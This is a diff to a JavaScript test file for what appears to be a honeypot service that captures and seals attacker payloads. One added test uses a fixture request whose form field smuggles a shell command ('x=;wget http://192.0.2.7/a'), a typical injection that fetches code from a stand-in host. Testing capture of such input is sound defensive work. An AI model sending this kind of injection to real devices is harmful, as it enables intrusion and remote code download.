@@ -7,7 +7,7 @@ import worker from "../../vault.js";
 import { dashboard } from "../../src/dashboard.js";
 import { createHmac } from "node:crypto";
 import { framed } from "../../src/frame.js";
-import { forget } from "../../src/index.js";
+import { forget, withLabyrinth } from "../../src/index.js";
 import { SENT_JS, drawPayloads, forgetPayloads, groupPayloads, keepPayload, payloads, readPayloads } from "../../src/payloads.js";
 import { makePair } from "../../src/seal.js";
 import { COPY_IN, copySome } from "../../src/vault-copy.js";
@@ -381,4 +381,17 @@ test("the cron of the vault does only what it is set up for", async () => {
   } finally {
     console.log = real;
   }
+});
+
+test("a site whose settings still say the box loses nothing", async () => {
+  const { vault, env } = await setUp();
+  const { LABYRINTH_VAULT, ...rest } = env;
+  const jobs = [];
+  const request = post("/goform/x", "x=;wget http://192.0.2.7/a&colour=blue");
+  const site = withLabyrinth(async () => new Response("no", { status: 404 }));
+  const asked = new Request(request, { headers: { ...Object.fromEntries(request.headers), "content-length": "38", "cf-connecting-ip": "203.0.113.9" } });
+  await (await site.fetch(asked, { ...rest, LABYRINTH_BOX: LABYRINTH_VAULT, LABYRINTH_AE: { writeDataPoint() {} }, LABYRINTH_DELAY_MS: "1", LABYRINTH_MIN_DELAY_MS: "1", LABYRINTH_MAX_DELAY_MS: "1" }, { waitUntil: (work) => jobs.push(work) })).text();
+  for (let i = 0; i < jobs.length; i++) await jobs[i];
+  assert.match((await vault.raw())[0].text, /colour=blue/);
+  assert.equal((await readPayloads(env))[0].sealed > 0, true);
 });
